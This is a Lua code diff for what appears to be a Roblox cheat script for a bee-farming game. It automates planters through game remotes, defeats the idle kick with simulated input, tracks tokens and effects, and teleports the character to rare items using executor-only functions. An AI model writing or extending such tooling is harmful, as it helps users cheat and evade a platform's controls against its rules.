+	return bonus * growth * duration / (duration + Actions.planterFieldPressure(field.Name))
+end
 
+function Actions.backoffLeft(key)
+	local all = Stats.backoff
+	local entry = type(all) == "table" and all[key]
+	return type(entry) == "table" and math.max(0, Utils.number(entry.at, 0, 0) - os.time()) or 0
+end
 
+function Actions.backoffFail(key)
+	local now = os.time()
+	local all = type(Stats.backoff) == "table" and Stats.backoff or {}
+	for name, entry in pairs(all) do
+		if type(entry) ~= "table" or now - Utils.number(entry.at, 0, 0) > Actions.PLANTER_BACKOFF_FORGET then
+			all[name] = nil
+		end
+	end
+	local fails = Utils.number(type(all[key]) == "table" and all[key].n, 0, 0) + 1
+	local delay = Actions.PLANTER_BACKOFF_STEPS[math.min(fails, #Actions.PLANTER_BACKOFF_STEPS)]
+	all[key] = { n = fails, at = now + delay }
+	Stats.backoff = all
+	return fails, delay
+end
 
+function Actions.backoffClear(key)
+	if type(Stats.backoff) == "table" then
+		Stats.backoff[key] = nil
+	end
+end
 
+function Actions.planterProblem(reason)
+	if Actions.planterWarning ~= reason then
+		Actions.planterWarning = reason
+		Logger.warn("[Planters] " .. reason)
+	end
+	Actions.backoffFail("planters")
+end
 
 function Actions.planterField(position, nearest)
 	local zones = workspace:FindFirstChild("FlowerZones")
@@ -1982,20 +4517,2044 @@ function Actions.planterField(position, nearest)
 	return best
 end
 
+function Actions.fieldAllowed(field, excludedFields)
+	return field ~= nil and not (excludedFields and excludedFields[field.Name])
+end
 
+function Actions.goToField(field, gen, interrupt)
+	return Mover.moveTo(field.Position + Vector3.new(0, 3, 0), gen, false, interrupt)
+end
 
+function Actions.harvestReady(growth, name, smoking, options, baseHours)
+	if (name == "Ticket Planter" or name == "Sticker Planter" or name == "Festive Planter") and growth < 1 then
+		return false
+	end
+	local ready = growth >= 1
+		or (options.harvestpct == true and growth * 100 >= options.harvestat)
+		or (options.harvesttime == true and baseHours ~= nil and growth * baseHours >= options.timetoharvest)
+	return ready and not (options.ignoresmoking == true and smoking)
+end
 
+function Actions.nectarBefore(left, right, options)
+	local leftLow = left.hours < options[left.name .. "min"]
+	local rightLow = right.hours < options[right.name .. "min"]
+	if leftLow ~= rightLow then
+		return leftLow
+	end
+	if leftLow and left.priority ~= right.priority then
+		return left.priority < right.priority
+	end
+	if left.hours ~= right.hours then
+		return left.hours < right.hours
+	end
+	if left.priority ~= right.priority then
+		return left.priority < right.priority
+	end
+	return left.name < right.name
+end
 
+function Actions.harvestPlanters(owned, generation, interrupt)
+	local function yield()
+		return interrupt ~= nil and interrupt()
+	end
+	for _, planter in ipairs(owned) do
+		if not Mover.isValid(generation) then
+			return false
+		end
+		if yield() then
+			return true
+		end
+		Actions.observePlanterField(planter, Actions.planterField(planter.Pos, true))
+		local growth = Utils.number(planter.GrowthPercent, 0, 0, 1)
+		local name = Actions.planterName(planter)
+		if
+			(growth >= 1 or Config.planters)
+			and Actions.harvestReady(growth, name, Actions.planterSmoking(planter), Config.pl, Actions.PlanterHours[name])
+		then
+			local field = Actions.planterField(planter.Pos, true)
+			if not field then
+				Actions.planterProblem("Waiting for the field of a ready planter")
+				Actions.planterNextCheck = os.clock() + 5
+				return Mover.isValid(generation)
+			end
+			if growth >= 1 or Actions.fieldAllowed(field, Config.pl.fieldsoff) then
+				if
+					not Actions.goToField(field, generation, interrupt)
+					or not Mover.moveTo(planter.Pos + Vector3.new(0, 3, 0), generation, false, interrupt)
+				then
+					if yield() then
+						return Mover.isValid(generation)
+					end
+					Actions.planterProblem("Could not reach a ready planter")
+					return Mover.isValid(generation)
+				end
+				Stats.currentTask = "Planters"
+				for _ = 1, 2 do
+					if planter.Active == false or not planter.PotModel or not planter.PotModel.Parent then
+						break
+					end
+					Game.fireRemote("PlanterModelCollect", planter.ActorID)
+					local deadline = os.clock() + 2.5
+					repeat
+						task.wait(0.2)
+					until not Mover.isValid(generation)
+						or planter.Active == false
+						or not planter.PotModel
+						or not planter.PotModel.Parent
+						or os.clock() > deadline
+				end
+				if planter.Active == false or not planter.PotModel or not planter.PotModel.Parent then
+					Actions.observePlanterField(planter, field, true)
+					Actions.PendingPlanterLoot = {
+						name = name,
+						field = field,
+						origin = planter.Pos + Vector3.new(0, 3, 0),
+						range = math.sqrt(field.Size.X * field.Size.X + field.Size.Z * field.Size.Z),
+					}
+					if not Actions.finishPlanterLoot(generation) then
+						return false
+					end
+				else
+					Actions.planterProblem("Planter harvest was not confirmed")
+					return Mover.isValid(generation)
+				end
+			end
+		end
+	end
+	return nil
+end
 
+function Actions.plantPlanters(generation, interrupt)
+	local function yield()
+		return interrupt ~= nil and interrupt()
+	end
+	local ready, reason = Actions.planterReady()
+	if not ready then
+		Actions.planterProblem(reason)
+		return Mover.isValid(generation)
+	end
+	local owned = Actions.ownedPlanters()
+	if #owned >= 3 or not Mover.isValid(generation) then
+		return Mover.isValid(generation)
+	end
+	local occupiedFields, occupiedTypes = {}, {}
+	for _, planter in ipairs(owned) do
+		local field = Actions.planterField(planter.Pos, true)
+		if field then
+			occupiedFields[field.Name] = true
+		end
+		occupiedTypes[Actions.planterName(planter)] = true
+	end
+	local hours, priorities = Actions.nectarHours(), {}
+	for nectar in pairs(Actions.NectarFields) do
+		if Config.pl[nectar] == true then
+			table.insert(priorities, {
+				name = nectar,
+				hours = hours[nectar] or 0,
+				priority = Utils.number(Config.pl[nectar .. "p"], 1, 1, 5),
+			})
+		end
+	end
+	table.sort(priorities, function(left, right)
+		return Actions.nectarBefore(left, right, Config.pl)
+	end)
+	local inventory = Actions.planterInventory()
+	if not inventory then
+		inventory = {}
+		for name in pairs(Config.pl.allowed) do
+			inventory[name] = true
+		end
+	end
+	for _, nectar in ipairs(priorities) do
+		if #owned >= 3 or not Mover.isValid(generation) then
+			break
+		end
+		local selected, rank = nil, -1
+		for name in pairs(inventory) do
+			local allowed = Config.pl.allowed[name] == true
+			if allowed and not occupiedTypes[name] and (Actions.PlanterRank[name] or 0) > rank then
+				selected, rank = name, Actions.PlanterRank[name] or 0
+			end
+		end
+		if selected then
+			local candidates = {}
+			local zones = workspace:FindFirstChild("FlowerZones")
+			for _, fieldName in ipairs(Actions.NectarFields[nectar.name]) do
+				local field = zones and zones:FindFirstChild(fieldName)
+				if not occupiedFields[fieldName] and Actions.fieldAllowed(field, Config.pl.fieldsoff) then
+					candidates[#candidates + 1] =
+						{ field = field, score = Actions.planterFieldScore(selected, field, nectar.name) }
+				end
+			end
+			table.sort(candidates, function(a, b)
+				return a.score > b.score or (a.score == b.score and a.field.Name < b.field.Name)
+			end)
+			for _, candidate in ipairs(candidates) do
+				local field, fieldName = candidate.field, candidate.field.Name
+				do
+					if yield() then
+						return Mover.isValid(generation)
+					end
+					if Actions.goToField(field, generation, interrupt) then
+						Stats.currentTask = "Planters"
+						Logger.info("[Planters] Planting " .. selected .. " at " .. fieldName)
+						Game.fireRemote("PlayerActivesCommand", { Name = selected })
+						task.wait(1)
+						local updated = Actions.ownedPlanters()
+						if #updated > #owned then
+							owned = updated
+							occupiedFields[fieldName], occupiedTypes[selected] = true, true
+						else
+							Actions.planterProblem("Planter placement was not confirmed")
+							return Mover.isValid(generation)
+						end
+					elseif yield() then
+						return Mover.isValid(generation)
+					else
+						Actions.planterProblem("Could not reach a planter field")
+						return Mover.isValid(generation)
+					end
+					break
+				end
+			end
+		end
+	end
+	Actions.planterWarning = nil
+	Actions.backoffClear("planters")
+	return Mover.isValid(generation)
+end
 
+local function setupAntiAFK()
+	local conn = LocalPlayer.Idled:Connect(function()
+		if Config.antiAFK and Runtime.alive then
+			pcall(function()
+				Services.VirtualUser:CaptureController()
+				Services.VirtualUser:ClickButton2(Vector2.new())
+			end)
+			Logger.info("[Anti-AFK] Prevented idle kick")
+		end
+	end)
+	table.insert(Runtime.connections, conn)
+end
+setupAntiAFK()
 
+local NiroX = (function()
+local function getService(n) return cloneref and cloneref(game:GetService(n)) or game:GetService(n) end
+local RunService, ReplicatedStorage, TweenService = getService("RunService"), getService("ReplicatedStorage"), getService("TweenService")
+local Lighting, HttpService, VirtualInputManager = getService("Lighting"), getService("HttpService"), getService("VirtualInputManager")
+local TeleportService = getService("TeleportService")
+local localPlayer = getService("Players").LocalPlayer
+local ScreenGui = localPlayer:FindFirstChild("PlayerGui") and localPlayer.PlayerGui:FindFirstChild("ScreenGui")
+local function auto() return setmetatable({}, { __index = function(t, k) local v = auto() rawset(t, k, v) return v end }) end
+Config.niroXAntilag = type(Config.niroXAntilag) == "table" and Config.niroXAntilag or {}
+local old = type(Config.perf) == "table" and Config.perf or {}
+local migrate = { tokens = "hidetokens", particles = "hideeffects", bees = "hidebees", flowers = "hidescenery", balloons = "hideballoons", textures = "destroytextures", decorations = "destroydecor", norender = "hide3d", players = "hideactors", bssui = "hidegameui", main = "antialag" }
+for _, k in ipairs({ "tokens", "particles", "precise", "dupedtokens", "stations", "bees", "flowers", "balloons", "textures", "decorations", "norender", "players", "bssui", "main" }) do
+	if Config.niroXAntilag[k] == nil then Config.niroXAntilag[k] = migrate[k] ~= nil and old[migrate[k]] == true end
+end
+local cfg = { antilag = Config.niroXAntilag, detected = {}, webhook = { enabled = false, url = "", dashboard = false, key = "", console = false } }
+setmetatable(cfg, { __index = function(t, k) local v = auto() rawset(t, k, v) return v end })
+local state = setmetatable({ rares = {} }, { __index = function() return nil end })
+local tokenFilter, tracked
+local threads, threadCount = { list = {} }, 0
+local connections = { list = {} }
+function connections:Add(name, c) if self.list[name] then self.list[name]:Disconnect() end self.list[name] = c return c end
+function connections:Get(name) return self.list[name] end
+function connections:Remove(name) if self.list[name] then self.list[name]:Disconnect() self.list[name] = nil end end
+local function secureCall(fn, _, ...) if type(fn) ~= "function" then return nil end local ok, v = pcall(fn, ...) if ok then return v end end
+local discord = { stats = auto(), Send = function() end }
+local gameApi = { Quests = { Get = function() return nil end }, Cache = function() return nil end, Event = function() end }
+local questData, buffs, cache, pathLinks = auto(), {}, auto(), {}
+local removelinks, pathNodes = {}, {}
+local function stopMovement() end
+local function saveCfg() saveConfig() end
+local logger = { log = function(t) Logger.info("[Detect] " .. tostring(t)) end }
+local ui = { Notify = function(a, b) Logger.warn("[" .. tostring(a) .. "] " .. tostring(b)) end }
+local function getRootPart() local c = localPlayer.Character return c and c:FindFirstChild("HumanoidRootPart") end
+local function distanceTo(p) local r = getRootPart() return r and (r.Position - p).Magnitude or math.huge end
+local availableFields, currentField = {}, nil
+local zones = workspace:FindFirstChild("FlowerZones")
+for _, z in ipairs(zones and zones:GetChildren() or {}) do availableFields[z.Name] = true end
+local function getFieldAt(point)
+	local params = RaycastParams.new()
+	params.FilterDescendantsInstances = { workspace.FlowerZones }
+	params.FilterType = Enum.RaycastFilterType.Include
+	local hit = workspace:Raycast(point - Vector3.new(0, 35, 0), Vector3.new(0, 50, 0), params)
+	if hit and hit.Instance.Parent.Name == "FlowerZones" then return hit.Instance end
+end
+local findMeteor
+local function findMatch(list, text, byKey)
+	if not byKey then
+		for _, item in ipairs(list) do
+			if not string.find(text, item, 1, true) then
+				continue
+			end
+			return item
+		end
+	else
+		for k in pairs(list) do
+			if not string.find(text, k, 1, true) then
+				continue
+			end
+			return k
+		end
+	end
+end
+tokenFilter = {
+		ignored = {
+			AquaWave = true,
+			BeamShot = true,
+			BeesmasLightsFallingStar = true,
+			Bubble = true,
+			BubbleBloatCollect = true,
+			CCRocket = true,
+			CCRocketCrosshairs = true,
+			CCRocketCrosshairsOld = true,
+			DiamondDrain = true,
+			EggShield = true,
+			FallingCoal = true,
+			FallingCoconut = true,
+			FallingSnowflake = true,
+			FallingStar = true,
+			FieldRectPulses = true,
+			FieldStar = true,
+			GoldenRake = true,
+			GummyStar = true,
+			Gummyball = true,
+			HoneyHammer = true,
+			InspireStar = true,
+			JellyBeanToss = true,
+			KickableCoconut = true,
+			KickedComboCoconut = true,
+			LocalFlames = true,
+			MechsquitoShot = true,
+			MythicMeteor = true,
+			OrbExplode = true,
+			PartyPopper = true,
+			PetalShuriken = true,
+			PluckedPetal = true,
+			PopStar = true,
+			PorcelainDipperAbility = true,
+			PuffshroomSporeThrow = true,
+			RectPulse = true,
+			RingPulse = true,
+			ScorchingStar = true,
+			SnowballThrow = true,
+			SnowflakeBreeze = true,
+			SpotlightBeam = true,
+			StarSaw = true,
+			StarShowerGuide = true,
+			StickerTokenBeam = true,
+			SweepArch = true,
+			Triangulate = true,
+			WaterRipple = true,
+		},
+		dupedmap = {
+			["rbxassetid://1472425802"] = "dupedbear",
+			["rbxassetid://1472580249"] = "dupedbear",
+			["rbxassetid://1472532912"] = "dupedbear",
+			["rbxassetid://2032949183"] = "dupedbear",
+			["rbxassetid://1472491940"] = "dupedbear",
+			["rbxassetid://1489734171"] = "dupedbear",
+			["rbxassetid://1837410537"] = "dupedbear",
+			["http://www.roblox.com/asset/?id=5877939956"] = "dupedsmiley",
+		},
+		list = {},
+		LocalFX = function(owner, effectName, effectData)
+			if effectName ~= "LocalTargetPracticeBeam" or effectData.Action ~= "Make" or effectData.Player ~= localPlayer then
+				if effectName ~= "LocalTargetPracticeBeam" or effectData.Action ~= "Touch" then
+					if not ((effectName ~= "LocalTargetPracticeBeam" or effectData.Action ~= "TurnPurple") and (effectName ~= "PrecisionPopUp" or effectData.Player ~= localPlayer) or cfg.antilag.precise) then
+						return true
+					end
+
+					if effectName == "CogSawProjectile" then
+						local sawEntry = { Start = effectData.Pos1, End = effectData.Pos2 }
+						threadCount += 1
+						tracked.cogsaws[sawEntry] = true
+
+						threads.list[threadCount] = NiroTrack.delay(effectData.EndTime - workspace.ServerTime.Value, function()
+							if tracked then
+								tracked.cogsaws[sawEntry] = nil
+							end
+						end)
+
+						return true
+					end
+
+					if not (effectName == "LocalTargetPracticeBeam" or effectName == "Precise Shot" or effectName == "PrecisionPopUp") then
+						if not cfg.antilag.particles then
+							return true
+						end
+
+						if not (effectName ~= "Bubble" or effectData.Action ~= "Spawn") then
+							local bubbleEntry = { Name = true, ID = effectData.ID, Position = effectData.Pos, Gold = effectData.Gold }
+							threadCount += 1
+							tracked.bubbles[effectData.ID] = bubbleEntry
+
+							threads.list[threadCount] = NiroTrack.delay(effectData.Dur, function()
+								if tracked then
+									tracked.bubbles[effectData.ID] = nil
+								end
+							end)
+						elseif not (effectName ~= "Bubble" or effectData.Action ~= "Pop") then
+							tracked.bubbles[effectData.ID] = nil
+						elseif effectName ~= "FallingCoconut" or effectData.Target ~= localPlayer and not effectData.Combo then
+							if (effectName == "FallingStar" or effectName == "BeesmasLightsFallingStar") and effectData.Target == localPlayer then
+								local showerEntry = { Name = true, Position = effectData.Pos, Start = os.time() }
+								threadCount += 1
+								tracked.showers[showerEntry] = true
+
+								threads.list[threadCount] = NiroTrack.delay(2, function()
+									if tracked then
+										tracked.showers[showerEntry] = nil
+									end
+								end)
+							elseif not (effectName ~= "LocalFlames" or effectData.A ~= "N" or effectData.PID ~= localPlayer.UserId) then
+								local flameEntry = tracked.flames[effectData.P]
+
+								if not flameEntry then
+									local flameData = {
+										Name = true,
+										Position = effectData.P,
+										Size = 1.4 + 0.35 * (math.min(effectData.T, 6) - 1) / 5,
+										T = math.min(effectData.T, 6),
+										Dark = effectData.D,
+									}
+
+									tracked.flames[effectData.P] = flameData
+									threadCount += 1
+
+									threads.list[threadCount] = NiroTrack.delay(flameData.T, function()
+										if not (not tracked or flameData.Dark) then
+											tracked.flames[effectData.P] = nil
+										end
+									end)
+
+									threadCount += 1
+
+									threads:Add(threadCount, function()
+										while not (not task.wait(1) or not tracked) do
+											if not tracked.flames[effectData.P] then
+												break
+											end
+											flameData.T = flameData.T - 1
+											flameData.Size = 1.4 + 0.35 * (flameData.T - 1) / 5
+										end
+									end)
+								else
+									threadCount += 1
+									flameEntry.Dark = effectData.D
+									flameEntry.T = math.min(effectData.T, 6)
+
+									threads.list[threadCount] = NiroTrack.delay(flameEntry.T, function()
+										if tracked then
+											tracked.flames[effectData.P] = nil
+										end
+									end)
+								end
+							elseif effectName == "MythicMeteor" then
+								local meteorEntry = { Name = true, Position = effectData.Pos, Size = Vector2.new(effectData.Radius, 0) }
+								threadCount += 1
+								tracked.meteors[meteorEntry] = true
+
+								threads.list[threadCount] = NiroTrack.delay(effectData.FallDuration, function()
+									if tracked then
+										tracked.meteors[meteorEntry] = nil
+									end
+								end)
+							elseif not (effectName ~= "FieldStar" or not ((effectData.Action == "Make" or effectData.Action == "Destroy") and effectData.Type == "Guiding Star")) then
+								tracked.guiding[effectData.Zone] = effectData.Action == "Make" and 1 or nil
+							elseif effectName ~= "PluckedPetal" then
+								if not owner.ignored[effectName] then
+									return true
+								end
+							else
+								local petalEntry = { Name = true, ZoneName = effectData.ZoneName, Position = effectData.GoalPos }
+								threadCount += 1
+								tracked.petals[petalEntry] = true
+
+								threads.list[threadCount] = NiroTrack.delay(effectData.Duration, function()
+									if tracked then
+										tracked.petals[petalEntry] = nil
+									end
+								end)
+							end
+						elseif effectData.Radius == 20 then
+							local trackedEntry = { Name = true, Position = effectData.Pos }
+
+							if state.coconuts then
+								state.coconuts = state.coconuts + 1
+							end
+
+							threadCount += 1
+							tracked.crabcoconuts[trackedEntry] = os.time()
+
+							threads.list[threadCount] = NiroTrack.delay(2.6, function()
+								if tracked then
+									tracked.crabcoconuts[trackedEntry] = nil
+								end
+							end)
+						elseif effectData.Radius ~= 13 or not effectData.Friendly or not effectData.Combo or not cfg.autofarm.farmcombococonuts then
+							if not (effectData.Radius ~= 13 or not effectData.Friendly) then
+								local coconutEntry = { Name = true, Position = effectData.Pos, Start = os.time() }
+								threadCount += 1
+								tracked.coconuts[coconutEntry] = true
+
+								threads.list[threadCount] = NiroTrack.delay(effectData.Dur, function()
+									if tracked then
+										tracked.coconuts[coconutEntry] = nil
+									end
+								end)
+							end
+						else
+							local comboCoconutEntry = { Name = true, Position = effectData.Pos, Points = effectData.Points }
+							threadCount += 1
+							tracked.combococonuts[comboCoconutEntry] = true
+
+							threads.list[threadCount] = NiroTrack.delay(effectData.Dur, function()
+								if tracked then
+									tracked.combococonuts[comboCoconutEntry] = nil
+								end
+							end)
+						end
+					end
+				else
+					local preciseEntry = tracked.precise2[effectData.ID]
+
+					if preciseEntry then
+						preciseEntry.Touched = true
+					end
+
+					if not cfg.antilag.precise then
+						return true
+					end
+				end
+			else
+				tracked.precise2[effectData.ID] = { Name = true, ID = effectData.ID, Position = effectData.Pos, Mark = effectData.Mark }
+				tracked.precisegroup[effectData.ID] = effectData.FEID
+				threadCount += 1
+
+				threads.list[threadCount] = NiroTrack.delay(2.5, function()
+					if tracked then
+						tracked.precise2[effectData.ID] = nil
+						tracked.precisegroup[effectData.ID] = nil
+					end
+				end)
+
+				if not cfg.antilag.precise then
+					return true
+				end
+			end
+		end,
+		ClientCall = function(callName, callArg)
+			if callName == "CompleteQuest" or callName == "CompleteQuestFromPool" then
+				setthreadidentity(8)
+				local stats = discord.stats
+				stats["Quests Done"] = stats["Quests Done"] + 1
+				local questInfo = callName == "CompleteQuest" and secureCall(gameApi.Quests.Get, nil, callArg)
+				local displayName = callName == "CompleteQuest" and questInfo and questInfo.DisplayName or callArg
+				local npc = callName == "CompleteQuest" and questInfo and questInfo.NPC or callArg
+				local v122 = callName == "CompleteQuestFromPool" and gameApi:Cache({ "Totals", "QuestPoolCounts", npc }) or npc == "Black Bear" and table.find(questData.blackbear, displayName) or npc == "Mother Bear" and table.find(questData.motherbear, displayName) or npc == "Panda Bear" and table.find(questData.pandabear, displayName) or npc == "Science Bear" and table.find(questData.sciencebear, displayName) or npc == "Dapper Bear" and table.find(questData.dapperbear, displayName) or npc == "Spirit Bear" and table.find(questData.spiritbear, displayName) or 0
+
+				if callName == "CompleteQuestFromPool" then
+					local lastQuestName = gameApi:Cache({ "Quests", "PoolLastQuests", npc })
+					local lastQuest = secureCall(gameApi.Quests.Get, nil, lastQuestName)
+					displayName = lastQuest.DisplayName or lastQuest.Name
+				end
+
+				discord.Send(string.gsub(string.gsub(displayName, npc .. ": ", ""), "Bear 2", "Bear"), (npc == "Polar Bear" and "Polar Power: " .. string.gsub(buffs.PolarBear.Text, "x", "") .. " <:PolarPower:1290695100439072798>" or "Total " .. string.gsub(npc, "Bear 2", "Bear") .. " Quests: " .. v122) .. "\nTimestamp: <t:" .. os.time() .. ":R>")
+			end
+		end,
+		StationSpawn = function(stationData)
+			tracked.marks[stationData.Id] = { Position = stationData.Model.Base.Position, Size = Vector2.new(stationData.Radius, 0) }
+			local now = os.clock()
+
+			while not stationData.Model:FindFirstChild("Sign") and os.clock() - now < 1 do
+				RunService.Heartbeat:Wait()
+			end
+
+			if not (not tracked or stationData.Model.Sign.FrontDecal.Texture ~= "http://www.roblox.com/asset/?id=8173559749") then
+				tracked.precisemark[stationData.Id] = true
+			end
+		end,
+		TokenSpawn = function(tokenData)
+			if not cfg.detected.fastraretween or not (not state.stop and not state.fasttween and not state.stopfasttween and not (not state.rares[string.match(tokenData.Icon, "%d+")] and (not state.rares.Sticker or not tokenData.Rainbow))) then
+				if tokenData.Icon ~= "rbxassetid://1629547638" then
+					local tokenEntry = { Name = true, Position = tokenData.Pos, Rainbow = tokenData.Rainbow, Icon = tokenData.Icon }
+					threadCount += 1
+					tracked.tokens[tokenEntry] = true
+
+					threads.list[threadCount] = NiroTrack.delay(tokenData.Dur, function()
+						if tracked then
+							tracked.tokens[tokenEntry] = nil
+						end
+					end)
+				else
+					local tokenEntry = { Name = true, Position = tokenData.Pos, Rainbow = tokenData.Rainbow, Icon = tokenData.Icon }
+					threadCount += 1
+					tracked.tokenlink[tokenEntry] = true
+
+					threads.list[threadCount] = NiroTrack.delay(tokenData.Dur, function()
+						if tracked then
+							tracked.tokenlink[tokenEntry] = nil
+						end
+					end)
+				end
+			else
+				local distance = distanceTo(tokenData.Pos)
+				local tween = TweenService:Create(getRootPart(), TweenInfo.new(distance / 200, Enum.EasingStyle.Linear, Enum.EasingDirection.Out), { CFrame = CFrame.new(tokenData.Pos) })
+				stopMovement()
+				state.fasttween = true
+				tween:Play()
+				threadCount += 1
+
+				threads:Add(threadCount, function()
+					tween.Completed:Wait()
+					task.wait(distance > 200 and 0.3 or 0.1)
+					state.fasttween = nil
+				end)
+			end
+		end,
+		DupedTokenSpawn = function(owner, tokenData)
+			local tokenEntry = { Name = true, ID = tokenData.ID, Position = tokenData.Pos, Icon = tokenData.Icon, Start = os.clock() }
+			local listName = owner.dupedmap[tokenData.Icon] or "dupedtokens"
+			tracked[listName][tokenData.ID] = tokenEntry
+			threadCount += 1
+
+			threads.list[threadCount] = NiroTrack.delay(tokenData.EndTime - workspace.ServerTime.Value, function()
+				if tracked then
+					tracked[listName][tokenData.ID] = nil
+				end
+			end)
+		end,
+		DupedTokenDestroy = function(tokenId)
+			tracked.dupedbear[tokenId] = nil
+			tracked.dupedsmiley[tokenId] = nil
+			tracked.dupedtokens[tokenId] = nil
+		end,
+		DupedTokenCharge = function(tokenId)
+			local tokenEntry = tracked.dupedbear[tokenId] or tracked.dupedsmiley[tokenId] or tracked.dupedtokens[tokenId]
+
+			if tokenEntry then
+				tokenEntry.ChargeStart = os.clock()
+			end
+		end,
+		DupedTokenUncharge = function(tokenId)
+			local tokenEntry = tracked.dupedbear[tokenId] or tracked.dupedsmiley[tokenId] or tracked.dupedtokens[tokenId]
+
+			if tokenEntry then
+				tokenEntry.ChargeStart = nil
+			end
+		end,
+	}
+local function startTracking()
+	tracked = {
+		antfire = {},
+		aphids = {},
+		avoid = {},
+		balloons = {},
+		blooms = {},
+		bubbles = {},
+		clouds = {},
+		cococrab = {},
+		coconuts = {},
+		combococonuts = {},
+		commando = {},
+		crabcoconuts = {},
+		dupedbear = {},
+		dupedsmiley = {},
+		dupedtokens = {},
+		fireflies = {},
+		flames = {},
+		fuzzbombs = {},
+		guiding = {},
+		grenades = {},
+		kingbeetle = {},
+		leaves = {},
+		marks = {},
+		meteors = {},
+		mobs = {},
+		petals = {},
+		planters = {},
+		precise = {},
+		precise2 = {},
+		precisegroup = {},
+		precisemark = {},
+		puffshrooms = {},
+		puppyball = {},
+		showers = {},
+		slots = {},
+		snowbear = {},
+		sprinklers = {},
+		sprouts = {},
+		stickers = {},
+		stumpsnail = {},
+		triangulate = {},
+		tunnelbear = {},
+		totems = {},
+		tokenlink = {},
+		tokens = {},
+		stickbug = {},
+		stickbugtext = {},
+		giftedvicious = {},
+		vicious = {},
+		windy = {},
+		windymob = {},
+		cogs = {},
+		mech = {},
+		cogturrets = {},
+		cogsaws = {},
+		goldcogs = {},
+		megamech = {},
+		partycog = {},
+		partymech = {},
+		partycogturret = {},
+		partymegamech = {},
+	}
+
+	if workspace:FindFirstChild("Collectibles") then
+		local function v69(target)
+			local distance = distanceTo(target)
+			local tween = TweenService:Create(getRootPart(), TweenInfo.new(distance / 200, Enum.EasingStyle.Linear, Enum.EasingDirection.Out), { CFrame = CFrame.new(target) })
+			stopMovement()
+			logger.log("Collecting rare item")
+			state.fasttween = true
+			tween:Play()
+			tween.Completed:Wait()
+			task.wait(distance > 200 and 0.3 or 0.1)
+			state.fasttween = nil
+		end
+
+		connections:Add("collectibles", workspace.Collectibles.ChildAdded:Connect(function(n)
+			local u = n.FrontDecal.Texture
+
+			if cfg.detected.fastraretween and not state.stop and not state.fasttween and not state.stopfasttween and (state.rares[string.match(u, "%d+")] or state.rares.Sticker and n:FindFirstChild("Spots")) then
+				v69(n.Position)
+			elseif u == "rbxassetid://1629547638" then
+				tracked.tokenlink[n] = true
+			else
+				tracked.tokens[n] = true
+			end
+		end))
+
+		connections:Add("collectibles2", workspace.Collectibles.ChildRemoved:Connect(function(n)
+			tracked.tokenlink[n] = nil
+			tracked.tokens[n] = nil
+		end))
+	end
+
+	local slotIcons = {
+		["rbxassetid://3690982763"] = "sprinkler",
+		["rbxassetid://3012679515"] = "coconut",
+		["rbxassetid://2863122826"] = "microconverter",
+		["rbxassetid://2863468407"] = "fielddice",
+		["rbxassetid://1838129169"] = "gumdrops",
+		["rbxassetid://2314214749"] = "stinger",
+	}
+
+	for _, child in ipairs(localPlayer.PlayerGui.ScreenGui.PlayerActivesGui:GetChildren()) do
+		threadCount += 1
+
+		connections:Add(threadCount, child.ChildAdded:Connect(function(n)
+			if n.Name == "ProtoTile" then
+				local H = slotIcons[n.Stage.IconLabel.Image]
+
+				if H then
+					tracked.slots[H] = child
+				end
+			end
+		end))
+
+		threadCount += 1
+
+		connections:Add(threadCount, child.ChildRemoved:Connect(function(n)
+			if n.Name == "ProtoTile" then
+				local l = slotIcons[n.Stage.IconLabel.Image]
+
+				if l then
+					tracked.slots[l] = nil
+				end
+			end
+		end))
+
+		local ProtoTile = child:FindFirstChild("ProtoTile")
+
+		if ProtoTile then
+			local slotName = slotIcons[ProtoTile.Stage.IconLabel.Image]
+
+			if slotName then
+				tracked.slots[slotName] = child
+			end
+		end
+	end
+
+	connections:Add("planters", workspace.Planters.ChildAdded:Connect(function(child)
+		if child.Name == "PlanterBulb" then
+			if child:FindFirstChild("Gui Attach") then
+				local textLabel = child["Gui Attach"]["Planter Gui"].Bar.TextLabel
+
+				table.insert(tracked.planters, {
+					field = getFieldAt(child.Position).Name,
+					position = child.Position,
+					name = string.match(textLabel.Text, "(.+)%s%("),
+					puffshrooms = child.PuffshroomSpores,
+					percent = child.GrowthPercent,
+					textLabel = textLabel,
+				})
+			end
+		end
+	end))
+
+	connections:Add("planters2", workspace.Planters.ChildRemoved:Connect(function(child)
+		if child.Name == "PlanterBulb" then
+			if child:FindFirstChild("Gui Attach") then
+				local planterName = string.match(child["Gui Attach"]["Planter Gui"].Bar.TextLabel.Text, "(.+)%s%(")
+
+				for i, planter in ipairs(tracked.planters) do
+					if planter.name == planterName then
+						table.remove(tracked.planters, i)
+						break
+					end
+				end
+			end
+		end
+	end))
+
+	for _, child in ipairs(workspace.Planters:GetChildren()) do
+		if not (child.Name ~= "PlanterBulb" or not child:FindFirstChild("Gui Attach")) then
+			local textLabel = child["Gui Attach"]["Planter Gui"].Bar.TextLabel
+			local field = getFieldAt(child.Position)
+
+			if field then
+				table.insert(tracked.planters, {
+					field = field.Name,
+					position = child.Position,
+					name = string.match(textLabel.Text, "(.+)%s%("),
+					puffshrooms = child.PuffshroomSpores,
+					percent = child.GrowthPercent,
+					textLabel = textLabel,
+				})
+			end
+		end
+	end
+
+	do
+		local bossMobKeys = {
+			["Coconut Crab (Lvl 12)"] = "cococrab",
+			["King Beetle (Lvl 7)"] = "kingbeetle",
+			["Stump Snail (Lvl 6)"] = "stumpsnail",
+			["Tunnel Bear (Lvl 9)"] = "tunnelbear",
+		}
+
+		local mobTrackers = {
+			Aphid = tracked.aphids,
+			Stick = tracked.stickbug,
+			Snowbear = tracked.snowbear,
+			["Windy Bee"] = tracked.windymob,
+			["Commando Chick"] = tracked.commando,
+			["Gifted Vicious"] = tracked.giftedvicious,
+			Vicious = tracked.vicious,
+		}
+
+		connections:Add("monsters", workspace.Monsters.ChildAdded:Connect(function(child)
+			local name = child.Name
+			local bossKey = bossMobKeys[name]
+
+			if not bossKey then
+				if name ~= "Mondo Chick (Lvl 8)" then
+					for k, mobTable in pairs(mobTrackers) do
+						if not string.find(name, k, 1, true) then
+							continue
+						end
+						mobTable[child] = true
+						return
+					end
+
+					tracked.mobs[child] = true
+				else
+					tracked.mondo = child
+				end
+			else
+				tracked[bossKey][child] = true
+			end
+		end))
+
+		connections:Add("monsters2", workspace.Monsters.ChildRemoved:Connect(function(child)
+			local name = child.Name
+			local bossKey = bossMobKeys[name]
+
+			if not bossKey then
+				if name ~= "Mondo Chick (Lvl 8)" then
+					for k, mobTable in pairs(mobTrackers) do
+						if not string.find(name, k, 1, true) then
+							continue
+						end
+						mobTable[child] = nil
+						return
+					end
+
+					tracked.mobs[child] = nil
+				else
